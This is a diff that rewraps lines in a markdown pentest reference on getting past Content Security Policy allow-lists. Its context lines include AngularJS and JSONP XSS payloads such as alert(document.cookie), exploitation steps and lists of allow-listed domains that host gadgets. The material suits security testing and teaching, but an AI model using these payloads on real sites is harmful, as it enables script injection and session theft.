@@ -2,7 +2,9 @@
 
 ## Overview
 
-CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts JSONP, bundled JS framework, or user-uploadable file storage. Attacker w/ HTML injection loads gadget from permitted domain.
+CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
+JSONP, bundled JS framework, or user-uploadable file storage. Attacker w/ HTML
+injection loads gadget from permitted domain.
 
 > **Usage**: When CSP whitelists below domain, corresponding payload achieves JS exec despite policy.
 
@@ -15,7 +17,8 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 
 ## Exploitation
 
-1. Extract CSP: `curl -si https://target.example.com/ | grep -i content-security-policy`
+1. Extract CSP: `curl -si https://target.example.com/ | grep -i
+   content-security-policy`
 2. List domains in `script-src` and `default-src`
 3. Cross-reference catalog for matching gadget
 4. Inject `<script>` payload at XSS injection point
@@ -26,7 +29,8 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 
 ### Common Callback Param Names
 
-`callback`, `cb`, `jsonp`, `jsonpCallback`, `_callback`, `cbfn`, `j`, `func`, `_jsonp`, `jsonCallback`, `onload`
+`callback`, `cb`, `jsonp`, `jsonpCallback`, `_callback`, `cbfn`, `j`, `func`,
+`_jsonp`, `jsonCallback`, `onload`
 
 ### Google Domains
 
@@ -106,7 +110,8 @@ CSP whitelist for 3rd-party domain → script exec vector when whitelisted hosts
 <div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
 ```
 
-Domains: `ajax.googleapis.com`, `cdn.jsdelivr.net`, `cdnjs.cloudflare.com`, `code.angularjs.org`, `unpkg.com`, `st3.zoom.us`
+Domains: `ajax.googleapis.com`, `cdn.jsdelivr.net`, `cdnjs.cloudflare.com`,
+`code.angularjs.org`, `unpkg.com`, `st3.zoom.us`
 
 ### Sub-technique B: ng-csp + ng-focus + orderBy (Angular 1.4-1.8)
 
@@ -117,7 +122,8 @@ Domains: `ajax.googleapis.com`, `cdn.jsdelivr.net`, `cdnjs.cloudflare.com`, `cod
 </body>
 ```
 
-Domains: `gstatic.com`, `ssl.gstatic.com`, `s.ytimg.com`, `kendo.cdn.telerik.com`
+Domains: `gstatic.com`, `ssl.gstatic.com`, `s.ytimg.com`,
+`kendo.cdn.telerik.com`
 
 ### Sub-technique C: ng-csp + ng-repeat + $eval (Angular 1.2-1.5)
 
@@ -285,7 +291,10 @@ alert(document.cookie)({"error":"token_revoked"})
 
 ## Key Takeaways
 
-- CSP whitelist for broadly-scoped 3rd-party domain = potential script exec vector. Whitelist only as strong as least-safe endpoint.
-- JSONP `callback` reflection = most prevalent gadget; check on any whitelisted domain serving JSON APIs.
-- CDNs serving user-controlled files (jsdelivr GitHub proxy, Shopify, Vercel Blob) → attacker-hosted payloads loadable from whitelisted origin.
+- CSP whitelist for broadly-scoped 3rd-party domain = potential script exec
+  vector. Whitelist only as strong as least-safe endpoint.
+- JSONP `callback` reflection = most prevalent gadget; check on any whitelisted
+  domain serving JSON APIs.
+- CDNs serving user-controlled files (jsdelivr GitHub proxy, Shopify, Vercel
+  Blob) → attacker-hosted payloads loadable from whitelisted origin.
 - `onload` callback params on CAPTCHA/analytics scripts commonly overlooked.
